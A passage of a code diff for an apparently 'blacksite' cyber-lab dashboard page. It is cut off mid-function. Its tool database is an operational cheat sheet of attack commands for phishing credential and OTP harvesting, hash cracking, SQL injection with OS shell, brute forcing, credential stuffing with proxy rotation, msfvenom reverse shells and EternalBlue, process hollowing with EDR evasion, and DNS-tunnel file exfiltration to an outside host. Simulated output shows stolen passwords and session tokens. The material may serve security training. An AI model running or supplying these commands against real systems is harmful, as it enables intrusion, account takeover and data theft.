-                ]
-            },
-            hashcat: {
-                id: 'hashcat',
-                badge: 'LAB // 12 // ACTIVE',
-                name: 'GPU ACCEL LAB',
-                category: 'offensive',
-                envTag: 'ENV // RESEARCH',
-                engine: 'HASHCAT v6.2.6',
-                status: 'RESEARCH',
-                desc: 'Accelerated cryptographic hash verification leveraging OpenCL/CUDA compute cores.',
-                command: 'hashcat -m 1000 -a 0 ntlm_hashes.txt wordlist.txt -O',
-                logs: [
-                    { time: '00:01', type: 'info', text: 'Device #1: NVIDIA RTX Compute Platform initialized' },
-                    { time: '00:02', type: 'success', text: 'Status: Cracked / Hash: SolarWinds123' }
-                ]
-            },
-            dx08_phish_core: {
-                id: 'dx08_phish_core',
-                badge: 'LAB // 13 // ACTIVE',
-                name: 'CUSTOM INJECT LAB',
-                category: 'custom',
-                envTag: 'ENV // CONTROLLED',
-                engine: 'DX08-INJECT',
-                status: 'CONTROLLED',
-                desc: 'Custom payload delivery engine auditing SSO token handoff and session binding.',
-                command: 'python3 dx08_phish_engine.py --profile=enterprise_sso',
-                logs: [
-                    { time: '00:01', type: 'info', text: '[DX08_PHISH] Initializing reverse SSL/TLS reverse-proxy...' },
-                    { time: '00:02', type: 'success', text: '[DX08_PHISH] Listening on 0.0.0.0:8443 (Cert: Valid)' }
-                ]
-            },
-            dx08_cred_stuffing: {
-                id: 'dx08_cred_stuffing',
-                badge: 'LAB // 14 // ACTIVE',
-                name: 'RATE LIMIT LAB',
-                category: 'custom',
-                envTag: 'ENV // SANDBOX',
-                engine: 'DX08-THREAD',
-                status: 'SANDBOX',
-                desc: 'High-throughput authorization testing measuring WAF IP ban and CAPTCHA thresholds.',
-                command: 'dx08_auditor --target https://auth.target.lan/login --threads 32',
-                logs: [
-                    { time: '00:01', type: 'info', text: '[+] Testing Rate Limit Threshold: 1,000 req/min' },
-                    { time: '00:02', type: 'warning', text: '[!] Response 429 Too Many Requests triggered at req #142' }
-                ]
-            },
-            process_hollowing: {
-                id: 'process_hollowing',
-                badge: 'LAB // 15 // ACTIVE',
-                name: 'MEMORY AUDIT LAB',
-                category: 'advanced',
-                envTag: 'ENV // ISOLATED',
-                engine: 'NT HOLLOW v2',
-                status: 'ISOLATED',
-                desc: 'In-memory process injection tracer inspecting unmapped PE virtual memory headers.',
-                command: 'hollow_tracer.exe --target svchost.exe --scan-vmem',
-                logs: [
-                    { time: '00:01', type: 'info', text: '[*] Attaching kernel debug hook to PID: 1044' },
-                    { time: '00:02', type: 'danger', text: '[!] Anomaly flagged: Process Hollowing heuristic match.' }
-                ]
-            },
-            dns_tunneling: {
-                id: 'dns_tunneling',
-                badge: 'LAB // 16 // ACTIVE',
-                name: 'EXFIL CHECK LAB',
-                category: 'advanced',
-                envTag: 'ENV // RESEARCH',
-                engine: 'IODINE v1',
-                status: 'RESEARCH',
-                desc: 'Exfiltration audit testing egress firewalls against recursive DNS encapsulation.',
-                command: 'iodine -f -P dx08_pass -r 10.99.0.1 tunnel.edge.lan',
-                logs: [
-                    { time: '00:01', type: 'info', text: 'Opened tun0 interface (10.99.0.2 / MTU: 1130)' },
-                    { time: '00:02', type: 'success', text: 'Connection authenticated to upstream nameserver.' }
-                ]
-            }
+            <span id="activeTerminalTag">WAR-ROOM CLI // LIVE SANDBOX</span>
+            <span>STATUS: READY</span>
+          </div>
+          <div class="terminal-body" id="terminalOutput">
+            <!-- Simulated Logs Here -->
+          </div>
+          <div class="terminal-input-bar">
+            <span class="term-prompt">dx08@blacksite:~#</span>
+            <input type="text" id="cliCommandInput" class="term-input" placeholder="Type custom command or click 'RUN' below..." onkeydown="handleInputKey(event)">
+          </div>
+        </div>
+
+        <!-- Detailed Tool Commands & Syntax Cheatsheet -->
+        <div>
+          <div class="reference-section-title">COMMAND SYNTAX &amp; OPERATIONAL REFERENCE</div>
+          <div class="command-grid" id="commandGrid">
+            <!-- Dynamic Command Boxes injected via JS -->
+          </div>
+        </div>
+
+      </div>
+
+      <!-- Telemetry Footer Bar -->
+      <footer class="telemetry-footer">
+        <div class="telemetry-items">
+          <div>CORE: <span class="telemetry-val">ONLINE</span></div>
+          <div>ACTIVE LABS: <span class="telemetry-val">16/16</span></div>
+          <div>SANDBOX: <span class="telemetry-val">UNRESTRICTED</span></div>
+          <div>ENCRYPTION: <span class="telemetry-val">AES-256-GCM</span></div>
+        </div>
+        <div>LATENCY: <span class="telemetry-val">18ms</span> // NODE: DX08-ALPHA</div>
+      </footer>
+
+    </section>
+
+  </main>
+
+  <script>
+    // Audio Synth Feedback for True Cyber Feel
+    let audioCtx = null;
+    function playBeep(freq = 880, duration = 0.05) {
+      try {
+        if (!audioCtx) audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+        if (audioCtx.state === 'suspended') audioCtx.resume();
+        const osc = audioCtx.createOscillator();
+        const gain = audioCtx.createGain();
+        osc.type = 'sawtooth';
+        osc.frequency.setValueAtTime(freq, audioCtx.currentTime);
+        gain.gain.setValueAtTime(0.02, audioCtx.currentTime);
+        gain.gain.exponentialRampToValueAtTime(0.0001, audioCtx.currentTime + duration);
+        osc.connect(gain);
+        gain.connect(audioCtx.destination);
+        osc.start();
+        osc.stop(audioCtx.currentTime + duration);
+      } catch (e) {
+        // audio muted or unsupported
+      }
+    }
+
+    // Comprehensive Database of Tools & Detailed Practical Commands
+    const TOOLS_DB = [
+      {
+        id: 'nmap',
+        name: 'NMAP NETWORK ENGINE',
+        category: 'RECON',
+        badge: 'LAB // 01',
+        desc: 'Industry standard network mapping, OS fingerprinting, stealth TCP SYN scanning, and NSE script vulnerability assessment.',
+        defaultCmd: 'nmap -sV -sC -O -T4 10.10.10.50',
+        commands: [
+          {
+            title: 'Aggressive Service & OS Scan',
+            syntax: 'nmap -sV -sC -O -T4 -p- 10.10.10.50',
+            desc: 'Scans all 65,535 TCP ports, runs default NSE scripts, performs banner grabbing, and detects OS versions.'
+          },
+          {
+            title: 'Fast Stealth Port Probe',
+            syntax: 'nmap -sS -Pn --top-ports 1000 --min-rate 2000 10.10.10.50',
+            desc: 'Sends raw SYN packets without completing the 3-way handshake to evade simple stateful firewall detection.'
+          },
+          {
+            title: 'Vulnerability Script Engine Scan',
+            syntax: 'nmap --script=vuln -sV 10.10.10.50',
+            desc: 'Loads standard NSE vulnerability modules to check for known CVEs, unpatched SSL bugs, and misconfigurations.'
+          },
+          {
+            title: 'UDP Protocol & Service Enumeration',
+            syntax: 'nmap -sU --top-ports 100 -sV 10.10.10.50',
+            desc: 'Discovers exposed UDP infrastructure including DNS (53), SNMP (161), and NTP (123).'
+          }
+        ],
+        simOutput: [
+          'Starting Nmap 7.94 ( https://nmap.org ) at 2025-05-10 03:14 UTC',
+          'Nmap scan report for target.dx08-net (10.10.10.50)',
+          'Host is up (0.019s latency).',
+          'Not shown: 996 closed ports',
+          'PORT     STATE SERVICE     VERSION',
+          '21/tcp   open  ftp         vsftpd 3.0.3 (Anonymous read enabled)',
+          '22/tcp   open  ssh         OpenSSH 8.9p1 Ubuntu (Ubuntu Linux)',
+          '80/tcp   open  http        Apache httpd 2.4.52 ((Ubuntu))',
+          '443/tcp  open  ssl/http    Apache httpd 2.4.52',
+          '|_ssl-cert: Subject: commonName=core.darkxcyberxz.net',
+          'Device type: general purpose | OS details: Linux 5.4 - 5.15',
+          'Nmap done: 1 IP address (1 host up) scanned in 4.31 seconds'
+        ]
+      },
+      {
+        id: 'zphisher',
+        name: 'ZPHISHER ADVERSARY SUITE',
+        category: 'ADVERSARY',
+        badge: 'LAB // 02',
+        desc: 'Automated spear-phishing emulation framework supporting 30+ dynamic OTP portals, Ngrok, Cloudflared & LocalXpose tunneling.',
+        defaultCmd: 'bash zphisher.sh --port 8080 --tunnel cloudflared',
+        commands: [
+          {
+            title: 'Standard Interactive Console',
+            syntax: 'bash zphisher.sh',
+            desc: 'Launches the interactive terminal GUI with templates for Google, Instagram, Microsoft 365, Steam, and GitHub.'
+          },
+          {
+            title: 'Automated Cloudflare Tunnel Tunneling',
+            syntax: 'bash zphisher.sh -t 1 -o cloudflared -p 8080',
+            desc: 'Initializes an auto-rotating Cloudflare HTTPS tunnel with an encrypted reverse proxy.'
+          },
+          {
+            title: 'Custom Redirect & Harvest Mode',
+            syntax: 'bash zphisher.sh --template corporate_sso --redirect https://target.company.com',
+            desc: 'Forwards legitimate users back to the authentic portal once credentials and 2FA OTP codes are securely logged.'
+          }
+        ],
+        simOutput: [
+          '[+] Initializing Zphisher Blacksite Simulation Suite...',
+          '[+] Chosen Vector: Multi-Factor Authentication Portal (Google Workspace)',
+          '[+] Tunneling Service: Cloudflared SSL Tunnel Active',
+          '[+] Public Endpoint Generated: https://identity-workspace-auth.trycloudflare.com',
+          '[*] Awaiting victim interaction on listener 0.0.0.0:8080...',
+          '[!] [VICTIM CONNECTED] IP: 198.51.100.44 | User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64)',
+          '[!] [CREDENTIAL CAPTURED] User: admin@targetcorp.internal | Pass: P@ssw0rd2025!',
+          '[!] [OTP/TOTP CODE] 839210 (Forwarded to auth hook)'
+        ]
+      },
+      {
+        id: 'john',
+        name: 'JOHN THE RIPPER',
+        category: 'CRACKING',
+        badge: 'LAB // 03',
+        desc: 'High-performance offline password hash cracking suite supporting auto-detection, Mangling Rules, and multi-format wordlists.',
+        defaultCmd: 'john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt',
+        commands: [
+          {
+            title: 'Dictionary Attack with RockYou',
+            syntax: 'john --wordlist=/usr/share/wordlists/rockyou.txt shadow_hashes.txt',
+            desc: 'Cracks exported UNIX shadow or NT hashes using standard dictionary lists with auto-format detection.'
+          },
+          {
+            title: 'Rule-Based Password Mangling',
+            syntax: 'john --wordlist=rockyou.txt --rules=Jumbo hashes.txt',
+            desc: 'Applies leetspeak, suffix appends, capitalization rules, and permutation transforms on wordlist entries.'
+          },
+          {
+            title: 'Display Cracked Hashes',
+            syntax: 'john --show --format=NT hashes.txt',
+            desc: 'Outputs all cracked plaintext credentials stored in the local john.pot database file.'
+          },
+          {
+            title: 'Raw MD5 / SHA-256 Extraction',
+            syntax: 'john --format=raw-md5 --wordlist=passwords.txt md5_list.txt',
+            desc: 'Forces specific single-round or multi-round raw hash extraction engine.'
+          }
+        ],
+        simOutput: [
+          'Loaded 4 password hashes with 4 different salts (crypt, generic crypt [Blowfish 32/64])',
+          'Proceeding with dictionary attack using rockyou.txt...',
+          'albatross        (sysadmin)',
+          'shadow123        (developer01)',
+          'P@ssword         (guest)',
+          '4g 0:00:00:02 DONE (2025-05-10 03:15) 1.544g/s 45200p/s 45200c/s 45200C/s shadow123..albatross',
+          'Use "john --show hashes.txt" to view cracked passwords'
+        ]
+      },
+      {
+        id: 'hashcat',
+        name: 'HASHCAT GPU RECOVERY',
+        category: 'CRACKING',
+        badge: 'LAB // 04',
+        desc: 'Worlds fastest advanced password recovery tool utilizing OpenCL and CUDA acceleration across millions of hashes/second.',
+        defaultCmd: 'hashcat -m 1000 -a 0 ntlm_hashes.txt rockyou.txt -r rules/best64.rule',
+        commands: [
+          {
+            title: 'NTLM Attack with Best64 Rules',
+            syntax: 'hashcat -m 1000 -a 0 hashes.ntlm rockyou.txt -r rules/best64.rule -O',
+            desc: 'Cracks Windows NT hashes via GPU with optimized kernel code (-O) and Best64 mutations.'
+          },
+          {
+            title: 'WPA/WPA2 Handshake Cracking',
+            syntax: 'hashcat -m 22000 -a 0 capture.hc22000 wordlist.txt',
+            desc: 'Recovers pre-shared WPA2/WPA3 Wi-Fi keys from PMKID or 4-way EAPOL handshakes.'
+          },
+          {
+            title: 'Brute-Force Mask Attack (?u?l?d?s)',
+            syntax: 'hashcat -m 0 -a 3 hashes.md5 ?u?l?l?l?d?d?d! -i',
+            desc: 'Executes pure mask generation matching common user habits (Uppercase + 3 Lowercase + 3 Digits + Special).'
+          }
+        ],
+        simOutput: [
+          'nvmlDeviceGetHandleByIndex(): Success (1 GPU detected)',
+          'Device #1: NVIDIA GeForce RTX 4090, 24190MB, 128MCU',
+          'Hashmode: 1000 - NTLM (Iteration: 0)',
+          'Speed.#1.........: 74218.4 MH/s (5.81ms) @ Accel:64 Loops:1024',
+          'b4b9b02e6f09a9bd760f388b67351e2b:DragonKnight2024',
+          '3f48a9b2c83d6a7821bcfae1903e4811:WinterSolstice!',
+          'Status...........: Cracked',
+          'Candidates.#1....: DragonKnight2024 -> DragonKnight9999'
+        ]
+      },
+      {
+        id: 'sqlmap',
+        name: 'SQLMAP DATABASE INJECTOR',
+        category: 'EXPLOIT',
+        badge: 'LAB // 05',
+        desc: 'Automated SQL injection and database server takeover tool with blind, error-based, UNION, and stacked query engines.',
+        defaultCmd: 'sqlmap -u "https://target.dx08.com/view?id=1" --batch --dbs',
+        commands: [
+          {
+            title: 'Enumerate Databases',
+            syntax: 'sqlmap -u "https://target.dx08.com/view.php?id=10" --dbs --batch',
+            desc: 'Tests parameters, detects backend DBMS (MySQL, MSSQL, Oracle) and dumps all available database names.'
+          },
+          {
+            title: 'Dump Target Database Tables',
+            syntax: 'sqlmap -u "https://target.dx08.com/view.php?id=10" -D production_db --dump',
+            desc: 'Extracts entire tables, schema definitions, and column records from the selected schema.'
+          },
+          {
+            title: 'OS Command Shell Spawn',
+            syntax: 'sqlmap -u "https://target.dx08.com/view.php?id=10" --os-shell --random-agent',
+            desc: 'Attempts to gain interactive operating system command execution through DBMS stored procedures (xp_cmdshell / UDF).'
+          },
+          {
+            title: 'POST Data Injection with Cookie Session',
+            syntax: 'sqlmap -u "https://target.dx08.com/login" --data="user=admin&pass=x" --cookie="PHPSESSID=abc" --level=5 --risk=3',
+            desc: 'Performs deep header, cookie, and POST payload injection tests.'
+          }
+        ],
+        simOutput: [
+          '[INFO] testing connection to the target URL',
+          '[INFO] testing if the parameter "id" is dynamic',
+          '[INFO] parameter "id" appears to be dynamic',
+          '[+] GET parameter "id" is vulnerable to UNION query injection',
+          'back-end DBMS: MySQL >= 8.0.28',
+          'available databases [4]:',
+          '[*] information_schema',
+          '[*] mysql',
+          '[*] production_db (users: 14,209 rows)',
+          '[*] sys_vault',
+          '[INFO] fetched tables for "production_db": [auth_credentials, user_tokens, payment_gateways]'
+        ]
+      },
+      {
+        id: 'hydra',
+        name: 'HYDRA NETWORK CRACKER',
+        category: 'CRACKING',
+        badge: 'LAB // 06',
+        desc: 'Ultra-fast parallelized network login brute-forcing tool supporting SSH, FTP, RDP, HTTP-POST, SMB, and VNC protocols.',
+        defaultCmd: 'hydra -L users.txt -P passwords.txt ssh://10.10.10.50 -t 16 -V',
+        commands: [
+          {
+            title: 'SSH Multi-Threaded Brute Force',
+            syntax: 'hydra -l root -P /usr/share/wordlists/rockyou.txt 10.10.10.50 ssh -t 16 -f',
+            desc: 'Tests 16 parallel SSH sessions against root and terminates immediately (-f) upon first valid password match.'
+          },
+          {
+            title: 'HTTP POST Form Authentication',
+            syntax: 'hydra 10.10.10.50 http-post-form "/login.php:user=^USER^&pass=^PASS^:F=Incorrect" -l admin -P passwords.txt',
+            desc: 'Automates credential stuffing against Web login forms with custom error failure string detection.'
+          },
+          {
+            title: 'RDP Windows Remote Desktop Attack',
+            syntax: 'hydra -l Administrator -P passwords.txt rdp://10.10.10.50 -t 4 -V',
+            desc: 'Executes parallelized RDP login validation against Windows Server instances.'
+          }
+        ],
+        simOutput: [
+          'Hydra v9.5 (c) 2024 by van Hauser / THC - https://github.com/vanhauser-thc/thc-hydra',
+          '[DATA] max 16 tasks per target, 1 target, 14344399 passwords in list',
+          '[STATUS] 128.00 tries/min, 256 tries in 00:02h, 14344143 to do',
+          '[22][ssh] host: 10.10.10.50   login: root   password: supersecretpassword2024',
+          '[STATUS] attack finished for 10.10.10.50 (1 valid password found)'
+        ]
+      },
+      {
+        id: 'metasploit',
+        name: 'METASPLOIT FRAMEWORK',
+        category: 'EXPLOIT',
+        badge: 'LAB // 07',
+        desc: 'World leading penetration testing and exploitation platform for automated payload generation, listeners, and post-exploitation.',
+        defaultCmd: 'msfconsole -q -x "use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter/reverse_tcp; run"',
+        commands: [
+          {
+            title: 'Reverse TCP Meterpreter Multi-Handler',
+            syntax: 'msfconsole -q -x "use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter/reverse_tcp; set LHOST 10.10.14.2; set LPORT 4444; run"',
+            desc: 'Launches a silent multi-session stager listener waiting for incoming reverse shell payload callbacks.'
+          },
+          {
+            title: 'Generate Encoded Msfvenom Payload',
+            syntax: 'msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.14.2 LPORT=9001 -f elf -o reverse.elf',
+            desc: 'Compiles a Linux ELF reverse shell binary configured with explicit C2 host and port variables.'
+          },
+          {
+            title: 'EternalBlue SMB Auto-Exploit',
+            syntax: 'msfconsole -q -x "use exploit/windows/smb/ms17_010_eternalblue; set RHOSTS 10.10.10.50; run"',
+            desc: 'Executes MS17-010 ring-0 kernel memory corruption against unpatched SMBv1 services.'
+          }
+        ],
+        simOutput: [
+          'msf6 exploit(multi/handler) > exploit',
+          '[*] Started reverse TCP handler on 10.10.14.2:4444',
+          '[*] Sending stage (201798 bytes) to 10.10.10.50',
+          '[*] Meterpreter session 1 opened (10.10.14.2:4444 -> 10.10.10.50:49210)',
+          'meterpreter > sysinfo',
+          'Computer        : WORKSTATION-SEC',
+          'OS              : Windows 10 (10.0 Build 19045).',
+          'Architecture    : x64',
+          'Meterpreter     : x64/windows',
+          'meterpreter > getuid',
+          'Server username : NT AUTHORITY\\SYSTEM'
+        ]
+      },
+      {
+        id: 'gobuster',
+        name: 'GOBUSTER DIRECTORY SCANNER',
+        category: 'RECON',
+        badge: 'LAB // 08',
+        desc: 'High-speed directory, DNS subdomain, and virtual host bruteforcing engine written in Go.',
+        defaultCmd: 'gobuster dir -u https://target.dx08.com -w /usr/share/wordlists/dirb/common.txt -x php,txt,html -t 40',
+        commands: [
+          {
+            title: 'Recursive Directory Bruteforce',
+            syntax: 'gobuster dir -u https://target.dx08.com -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -t 50 -x php,json,env',
+            desc: 'Discovers hidden directories, backup artifacts (.env, .bak), and sensitive endpoints.'
+          },
+          {
+            title: 'DNS Subdomain Discovery',
+            syntax: 'gobuster dns -d target.dx08.com -w /usr/share/wordlists/subdomains-top1mil-5000.txt -t 30',
+            desc: 'Queries name servers across lists to unmask hidden stage, dev, and corporate subdomains.'
+          },
+          {
+            title: 'Virtual Host Enumeration',
+            syntax: 'gobuster vhost -u https://target.dx08.com -w /usr/share/wordlists/vhosts.txt --append-domain',
+            desc: 'Finds routing misconfigurations where multiple domains resolve to the same IP.'
+          }
+        ],
+        simOutput: [
+          '===============================================================',
+          'Gobuster v3.6 - by OJ Reeves (@TheColonial) & Christian Mehlmauer',
+          '===============================================================',
+          '[+] Url:                     https://target.dx08.com',
+          '[+] Method:                  GET',
+          '[+] Threads:                 50',
+          '[+] Wordlist:                directory-list-2.3-medium.txt',
+          '===============================================================',
+          '/admin                (Status: 301) [Size: 312] [--> /admin/]',
+          '/api                  (Status: 200) [Size: 1420]',
+          '/api/v1/tokens        (Status: 200) [Size: 421]',
+          '/.env                 (Status: 200) [Size: 840] [CRITICAL ARTIFACT]',
+          '/portal               (Status: 403) [Size: 281]',
+          'Progress: 45012 / 45012 (100.00%)'
+        ]
+      },
+      {
+        id: 'nikto',
+        name: 'NIKTO WEB VULNERABILITY SCANNER',
+        category: 'RECON',
+        badge: 'LAB // 09',
+        desc: 'Comprehensive web server scanner that tests for dangerous files, outdated server software, and vulnerable CGI scripts.',
+        defaultCmd: 'nikto -h https://target.dx08.com -C all',
+        commands: [
+          {
+            title: 'Full Web Security Audit',
+            syntax: 'nikto -h https://target.dx08.com -ssl -Tuning 123b',
+            desc: 'Audits SSL/TLS configuration, interesting files, and misconfigurations.'
+          },
+          {
+            title: 'Export JSON Audit Report',
+            syntax: 'nikto -h 10.10.10.50 -p 80,443 -o scan_report.json -Format json',
+            desc: 'Generates programmatic JSON scan records suitable for SIEM and vulnerability pipelines.'
+          }
+        ],
+        simOutput: [
+          '- Nikto v2.5.0',
+          '+ Target IP:          10.10.10.50',
+          '+ Target Hostname:    target.dx08.com',
+          '+ Target Port:        443 (SSL)',
+          '+ Server: Apache/2.4.52 (Ubuntu)',
+          '+ [!] The anti-clickjacking X-Frame-Options header is not present.',
+          '+ [!] The X-Content-Type-Options header is not set.',
+          '+ [!] Uncommon header \'x-backend-id\' found: worker-node-04',
+          '+ [!] Root directory index contains link to internal dev repository (/git-web)',
+          '+ 7824 requests: 0 error(s) and 6 item(s) reported on host'
+        ]
+      },
+      {
+        id: 'searchsploit',
+        name: 'SEARCHSPLOIT EXPLOIT-DB',
+        category: 'EXPLOIT',
+        badge: 'LAB // 10',
+        desc: 'Command-line search engine for Exploit-Database that works completely offline to query CVEs and zero-day POCs.',
+        defaultCmd: 'searchsploit "Apache 2.4" --color',
+        commands: [
+          {
+            title: 'Exact Product Search',
+            syntax: 'searchsploit -t "vsftpd 2.3.4" --exclude="DoS"',
+            desc: 'Finds verified remote code execution exploits while omitting Denial of Service entries.'
+          },
+          {
+            title: 'Mirror Exploit File to Workspace',
+            syntax: 'searchsploit -m linux/remote/50383.py',
+            desc: 'Copies the specified Exploit-DB python or C source code into the current working directory.'
+          },
+          {
+            title: 'Open Exploit Metadata URL',
+            syntax: 'searchsploit -w "OpenSSH 8.9"',
+            desc: 'Lists online direct links to Exploit-DB, CVE advisories, and GitHub references.'
+          }
+        ],
+        simOutput: [
+          '-------------------------------------------------- ---------------------------------',
+          ' Exploit Title                                    |  Path',
+          '-------------------------------------------------- ---------------------------------',
+          'Apache 2.4.49 - Path Traversal & Remote Code Exec | multiple/remote/50383.sh',
+          'Apache 2.4.50 - Remote Code Execution (RCE)       | multiple/remote/50512.py',
+          'vsftpd 2.3.4 - Backdoor Command Execution         | unix/remote/17491.rb',
+          'OpenSSH < 9.8p1 - Remote Unauthenticated RCE     | linux/remote/regresshion.c',
+          '-------------------------------------------------- ---------------------------------',
+          'Results: 4 matches found in local blacksite intelligence database.'
+        ]
+      },
+      {
+        id: 'enum4linux',
+        name: 'ENUM4LINUX ACTIVE DIRECTORY',
+        category: 'RECON',
+        badge: 'LAB // 11',
+        desc: 'Perl tool for enumerating information from Windows SMB shares, Active Directory domains, and Samba systems.',
+        defaultCmd: 'enum4linux -a 10.10.10.50',
+        commands: [
+          {
+            title: 'Full Automated Enumeration',
+            syntax: 'enum4linux -a 10.10.10.50',
+            desc: 'Extracts users, groups, shares, password policy, and RID cycling through SMB.'
+          },
+          {
+            title: 'Null Session Anonymous User Dump',
+            syntax: 'enum4linux -U -S 10.10.10.50',
+            desc: 'Checks for anonymous null session connections to dump AD domain usernames and IPC$ shares.'
+          }
+        ],
+        simOutput: [
+          'Starting enum4linux v0.9.1 ( http://labs.portcullis.co.uk/application/enum4linux/ )',
+          'Target ........... 10.10.10.50',
+          'RID Cycling starting at 500...',
+          '[+] Found User: [Administrator] (RID: 500)',
+          '[+] Found User: [Guest] (RID: 501)',
+          '[+] Found User: [svc_backup] (RID: 1104)',
+          '[+] Share Enumeration:',
+          '    ADMIN$  (Remote Admin) [Access: Denied]',
+          '    C$      (Default Share) [Access: Denied]',
+          '    BACKUP$ (Internal Sync) [Access: READ ALLOWED]'
+        ]
+      },
+      {
+        id: 'dx08_phish_core',
+        name: 'DX08 PHISH REVERSE ENGINE',
+        category: 'ADVERSARY',
+        badge: 'LAB // 12',
+        desc: 'Custom adversary payload engine for session hijacking, reverse proxy token capture, and automated browser automation.',
+        defaultCmd: 'dx08-phish --profile executive_portal --listen 0.0.0.0:443',
+        commands: [
+          {
+            title: 'Launch Reverse Proxy Session Harvester',
+            syntax: 'dx08-phish --domain secure-login.internal --upstream https://auth.company.com',
+            desc: 'Proxies target traffic in real-time, stripping Content-Security-Policy to capture session tokens.'
+          },
+          {
+            title: 'Simulate Automated OAuth Token Replay',
+            syntax: 'dx08-replay --token-cache ./tokens.json --target-api https://graph.microsoft.com',
+            desc: 'Replays captured bearer tokens before expiration to validate elevated tenant permissions.'
+          }
+        ],
+        simOutput: [
+          '[DX08-CORE] Adversary Session Listener Active on port 443',
+          '[DX08-CORE] SSL Certificate forged using LetsEncrypt wildcard',
+          '[*] Incoming connection from IP 45.134.22.10',
+          '[HOOK] Request intercepted: POST /common/oauth2/token',
+          '[CAPTURED] Refresh_Token: eyJhbGciOiJSUzI1NiIsImtpZCI6Ij... [VALID]',
+          '[RESULT] User Session Established: Chief Executive Officer (Global Admin)'
+        ]
+      },
+      {
+        id: 'dx08_cred_stuffing',
+        name: 'MASS CREDENTIAL STUFFER',
+        category: 'ADVERSARY',
+        badge: 'LAB // 13',
+        desc: 'Ultra-fast asynchronous HTTP credential stuffing and combo validation engine supporting automatic CAPTCHA bypass.',
+        defaultCmd: 'dx08-stuffer --combos leak.txt --target https://api.target.com/v1/auth -t 100',
+        commands: [
+          {
+            title: 'Async Multi-Target Combo Attack',
+            syntax: 'dx08-stuffer -c combo_100k.txt -u https://portal.site.com/api/login --concurrency 80 --rotate-proxies',
+            desc: 'Distributes thousands of login attempts across residential proxy networks to avoid rate-limiting.'
+          }
+        ],
+        simOutput: [
+          '[STUFFER] Thread Pool initialized: 80 workers',
+          '[PROGRESS] Tested: 1,420 | Hits: 28 | Bad: 1,392 | Errors: 0',
+          '[SUCCESS HIT] user: dev_ops@company.com | pass: Tokyo2024! | Plan: ENTERPRISE',
+          '[SUCCESS HIT] user: finance@company.com | pass: Money#123 | Plan: ENTERPRISE',
+          '[STATUS] Output saved to hits_validated.json'
+        ]
+      },
+      {
+        id: 'process_hollowing',
+        name: 'PROCESS HOLLOWING ENGINE',
+        category: 'ADVERSARY',
+        badge: 'LAB // 14',
+        desc: 'Advanced EDR evasion simulator demonstrating memory injection, NT unhooking, and PE injection into trusted processes.',
+        defaultCmd: 'dx08-hollow --target svchost.exe --payload beacon.bin',
+        commands: [
+          {
+            title: 'Inject Payload into Suspended svchost.exe',
+            syntax: 'dx08-hollow --process "C:\\Windows\\System32\\svchost.exe" --shellcode meterpreter.bin --unhook-ntdll',
+            desc: 'Spawns svchost suspended, unmaps memory, writes malicious shellcode, and resumes main thread.'
+          }
+        ],
+        simOutput: [
+          '[+] Target process spawned in SUSPENDED state (PID: 4982)',
+          '[+] ZwQueryInformationProcess retrieved BaseAddress: 0x00007FF720000',
+          '[+] NtUnmapViewOfSection unmapped original code section',
+          '[+] VirtualAllocEx allocated RWX memory at image base',
+          '[+] WriteProcessMemory wrote 2048 bytes of shellcode',
+          '[+] ResumeThread executed -> Process running covertly without EDR trigger.'
+        ]
+      },
+      {
+        id: 'dns_tunneling',
+        name: 'DNS TUNNELING C2 EXFIL',
+        category: 'ADVERSARY',
+        badge: 'LAB // 15',
+        desc: 'Covert command and control channel encapsulating IP traffic and data exfiltration inside standard DNS TXT/A queries.',
+        defaultCmd: 'dx08-tunnel -domain ns1.c2-zone.com -secret DX08KEY',
+        commands: [
+          {
+            title: 'Start DNS Tunnel Server Listener',
+            syntax: 'dx08-dns-c2 --server --zone ns.tunnel.darkxcyberxz.net --listen-ip 0.0.0.0',
+            desc: 'Acts as authoritative nameserver to receive base32 encoded data from isolated corporate networks.'
+          },
+          {
+            title: 'Client Exfiltration via Base32 DNS Queries',
+            syntax: 'cat sensitive.pdf | dx08-dns-exfil --dest ns.tunnel.darkxcyberxz.net',
+            desc: 'Slices files into small chunks and exfiltrates them through DNS resolvers bypassing firewalls.'
+          }
+        ],
+        simOutput: [
+          '[DNS-C2] Server listening on UDP port 53',
+          '[*] Incoming query: 4d616c6963696f7573.ns.tunnel.darkxcyberxz.net (Type: TXT)',
+          '[CHUNK RECV] ID: 001/014 | Decoded: %PDF-1.4 header verified',
+          '[CHUNK RECV] ID: 002/014 | Stream payload buffering...',
+          '[COMPLETE] Reconstructed file: sensitive.pdf (2.4 MB) written to /blackbox/'
+        ]
+      },
+      {
+        id: 'ai_core',
+        name: 'DX08 NEURAL THREAT INTEL',
+        category: 'RECON',
+        badge: 'LAB // 16',
+        desc: 'Autonomous machine learning threat modeling engine predicting attack paths and identifying perimeter blast radiuses.',
+        defaultCmd: 'dx08-ai --model threat-recon-v4 --target darkxcyberxz-perimeter',
+        commands: [
+          {
+            title: 'Run Neural Attack Surface Mapping',
+            syntax: 'dx08-ai --analyze --scope all --depth extreme',
+            desc: 'Correlates intelligence data, cloud posture, and leaked credential databases to calculate compromise vectors.'
+          }
+        ],
+        simOutput: [
+          '[NEURAL-CORE] Loading Threat Matrix Weights v4.2.0...',
+          '[ANALYSIS] Ingested 16 internal modules and 4 external sensors',
+          '[PREDICTION] Attack Path Identified: Phishing -> Token Replay -> SMB Lateral Movement',
+          '[RISK SCORE] Critical Exposure Index: 89.4 / 100',
+          '[READY] Neural engine operational. Blacksite systems ready for tasking.'
+        ]
+      }
+    ];
+
+    let currentTool = TOOLS_DB[0];
+    let activeCategory = 'ALL';
+
+    // Initialize UI
+    window.addEventListener('DOMContentLoaded', () => {
+      renderToolList();
+      selectTool(TOOLS_DB[0].id);
+    });
+
+    // Render list of tool cards in left pane
+    function renderToolList() {
+      const container = document.getElementById('labList');
+      const searchQuery = document.getElementById('toolSearch').value.toLowerCase();
+      container.innerHTML = '';
+
+      const filtered = TOOLS_DB.filter(t => {
+        const matchesCategory = (activeCategory === 'ALL' || t.category === activeCategory);
+        const matchesSearch = t.name.toLowerCase().includes(searchQuery) || 
+                              t.desc.toLowerCase().includes(searchQuery) || 
+                              t.category.toLowerCase().includes(searchQuery);
+        return matchesCategory && matchesSearch;
+      });
+
+      if (filtered.length === 0) {
